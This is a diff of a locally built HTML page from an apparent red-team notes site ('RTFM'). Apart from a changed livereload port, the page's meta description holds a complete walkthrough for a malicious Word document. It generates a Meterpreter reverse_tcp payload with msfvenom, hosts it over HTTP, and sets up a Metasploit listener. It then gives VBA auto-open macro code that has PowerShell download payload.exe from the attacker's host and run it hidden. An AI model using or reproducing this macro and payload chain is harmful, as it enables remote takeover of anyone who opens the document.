@@ -1,5 +1,5 @@
 <!DOCTYPE html>
-<html lang="en" dir="ltr"><head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+<html lang="en" dir="ltr"><head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=44617&amp;path=livereload" data-no-instant defer></script>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" /><meta name="robots" content="noindex, nofollow" />
   <link rel="icon shortcut" href="/favicon.ico" sizes="32x32" />
@@ -9,7 +9,7 @@
 <link rel="apple-touch-icon" href="/apple-touch-icon.png" sizes="180x180" />
 <link fetchpriority="low" href="/site.webmanifest" rel="manifest" />
 <title>[02] VBS Macro Payload Execution – RTFM</title>
-  <meta name="description" content=" By: Prasanna | October 26, 2026 STEP 1: Set up client machine In the attacker machine generate a payload as shown below $ msfvenom -p windows/x64/meterpreter/reverse_tcp -f exe LHOST=192.168.10.10 LPORT=4444 -o payload.exe #### SET UP PYTHON SERVER TO HOST THE PAYLOAD $ python3 -m http.server Now start MSF CONSOLE and set up the listener $ msfdb run $ msf &gt; use exploi/multi/handler $ msf &gt; set payload windows/x64/meterpreter/reverse_tcp $ msf &gt; set LHOST 192.168.10.10 $ msf &gt; set LPORT 4444 $ msf &gt; run STEP 2: Malicious VBS Script In MS Word, embed the malicious VBS script by choosing View and click on Macros Next Create a macro called MyMacro Edit the macro and input the below mentioned VBA Code to that downloads and executes the payload. Sub Document_Open() MyMacro End Sub Sub AutoOpen() MyMacro End Sub Sub MyMacro() Dim str As String str = &#34;powershell (New-Object System.Net.WebClient).DownloadFile(&#39;http://192.168.10.10/payload.exe&#39;, &#39;payload.exe&#39;)&#34; Shell str, vbHide Dim exePath As String exePath = ActiveDocument.Path &amp; &#34;\&#34; &amp; &#34;payload.exe&#34; Wait (2) Shell exePath, vbHide End Sub Sub Wait(n As Long) Dim t As Date t = Now Do DoEvents Loop Until Now &gt;= DateAdd(&#34;s&#34;, n, t) End Sub Save the document as Macro Enabled and open the document to see the execution. " /><link rel="canonical" href="http://localhost:1313/docs/03_techniques/02-vbs-macro-payload-execution/" itemprop="url" />
+  <meta name="description" content=" By: Prasanna | October 26, 2026 STEP 1: Set up client machine In the attacker machine generate a payload as shown below $ msfvenom -p windows/x64/meterpreter/reverse_tcp -f exe LHOST=192.168.10.10 LPORT=4444 -o payload.exe #### SET UP PYTHON SERVER TO HOST THE PAYLOAD $ python3 -m http.server Now start MSF CONSOLE and set up the listener $ msfdb run $ msf &gt; use exploi/multi/handler $ msf &gt; set payload windows/x64/meterpreter/reverse_tcp $ msf &gt; set LHOST 192.168.10.10 $ msf &gt; set LPORT 4444 $ msf &gt; run STEP 2: Malicious VBS Script In MS Word, embed the malicious VBS script by choosing View and click on Macros Next Create a macro called MyMacro Edit the macro and input the below mentioned VBA Code to that downloads and executes the payload. Sub Document_Open() MyMacro End Sub Sub AutoOpen() MyMacro End Sub Sub MyMacro() Dim str As String str = &#34;powershell (New-Object System.Net.WebClient).DownloadFile(&#39;http://192.168.10.10/payload.exe&#39;, &#39;payload.exe&#39;)&#34; Shell str, vbHide Dim exePath As String exePath = ActiveDocument.Path &amp; &#34;\&#34; &amp; &#34;payload.exe&#34; Wait (2) Shell exePath, vbHide End Sub Sub Wait(n As Long) Dim t As Date t = Now Do DoEvents Loop Until Now &gt;= DateAdd(&#34;s&#34;, n, t) End Sub Save the document as Macro Enabled and open the document to see the execution. " /><link rel="canonical" href="http://localhost:44617/docs/03_techniques/02-vbs-macro-payload-execution/" itemprop="url" />
 
 <meta property="og:title" content="[02] VBS Macro Payload Execution">
 <meta
@@ -134,7 +134,7 @@ Save the document as Macro Enabled and open the document to see the execution.
   content="
     article
   ">
-<meta property="og:url" content="http://localhost:1313/docs/03_techniques/02-vbs-macro-payload-execution/"><meta property="article:section" content="docs">
+<meta property="og:url" content="http://localhost:44617/docs/03_techniques/02-vbs-macro-payload-execution/"><meta property="article:section" content="docs">
 
 <meta
   property="article:published_time"
